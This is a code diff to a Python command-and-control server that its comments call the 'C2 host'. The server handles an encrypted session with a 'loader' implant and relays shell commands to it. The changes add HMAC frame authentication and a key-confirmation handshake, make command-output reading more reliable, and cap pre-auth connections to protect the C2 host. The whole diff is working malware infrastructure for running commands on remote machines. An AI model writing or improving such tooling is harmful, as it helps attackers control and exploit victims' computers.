@@ -6,9 +6,14 @@ This server replies with a 16-byte server nonce; both derive a 32-byte
 session key with ChaCha20(secret, nonce=client_nonce[:12], ctr=1) over
 (client_nonce||server_nonce). Everything after that is framed:
 
-    u32be length | u32be counter | ChaCha20(payload)
+    u32be length | u32be counter | ChaCha20(payload) | HMAC-SHA256 tag (16B)
 
-Nonce per frame is [dir, ctr:4 big-endian, 0…]. From the loader's side
+The tag is HMAC-SHA256(session_key, dir||ctr||ct) truncated to 16 bytes;
+a bad tag or an unexpected counter aborts the session. After the key
+exchange both sides confirm it: the client sends the encrypted frame
+"NCH1" and the server answers with "NCH2".
+
+Nonce per frame is [dir, ctr:4 big-endian, 0...]. From the loader's side
 tx frames use dir 0 and rx frames dir 1, so the server mirrors that:
 send=1, recv=0.
 
@@ -131,17 +136,25 @@ def relay(conn, sess, a):
     if a.auto_cmd:
         data = b""
         end = time.time() + a.timeout
-        conn.settimeout(1.0)
+        # A delayed command (e.g. `sleep 2; echo hi`) must not be truncated:
+        # keep reading until the total budget or a sustained 6 s silence.
+        # The socket has no timeout while a frame is being read — a timeout
+        # mid-frame would discard the partial bytes and desynchronise the
+        # stream (observed: `seq 1 4000` cut at 3993). Idleness is detected
+        # with select() between frames instead.
+        conn.settimeout(None)
+        idle = 0.0
         try:
             sess.send(a.auto_cmd.encode() + b"\n")
             while time.time() < end:
-                try:
-                    data += sess.recv()
-                except socket.timeout:
-                    if data:
+                r, _, _ = select.select([conn], [], [], 2.0)
+                if not r:
+                    idle += 2.0
+                    if data and idle >= 6.0:
                         break
-                except EOFError:
-                    break
+                    continue
+                data += sess.recv()
+                idle = 0.0
         except OSError:
             pass
         sys.stdout.write(data.decode("utf-8", "replace"))
@@ -194,10 +207,20 @@ def main():
     # handshake timeout (pre-auth DoS).
     import threading
     session_lock = threading.Lock()
+    # Bound the number of concurrent pre-auth connections: one thread per
+    # accept with no cap lets an unauthenticated peer exhaust the C2 host
+    # with thousands of sockets even though each has a 3 s budget.
+    conn_slots = threading.Semaphore(32)
     done = threading.Event()
     preauth = min(a.timeout, 3.0)
 
     def handle(conn, addr):
+        try:
+            _handle(conn, addr)
+        finally:
+            conn_slots.release()
+
+    def _handle(conn, addr):
         conn.settimeout(preauth)
         conn.setsockopt(socket.SOL_SOCKET, socket.SO_KEEPALIVE, 1)
         for _opt, _val in (("TCP_KEEPIDLE", 10), ("TCP_KEEPINTVL", 5),
@@ -235,10 +258,14 @@ def main():
             if a.auto_cmd and (done.is_set() or time.monotonic() > total):
                 break
             continue
+        if not conn_slots.acquire(blocking=False):
+            print("[!] connection cap reached — rejecting %s:%d" % addr,
+                  file=sys.stderr)
+            conn.close()
+            continue
         threading.Thread(target=handle, args=(conn, addr), daemon=True).start()
-        if a.auto_cmd:
-            if done.wait(timeout=max(0.0, total - time.monotonic())):
-                break
+        if a.auto_cmd and done.is_set():
+            break
     srv.close()
     return 0
 
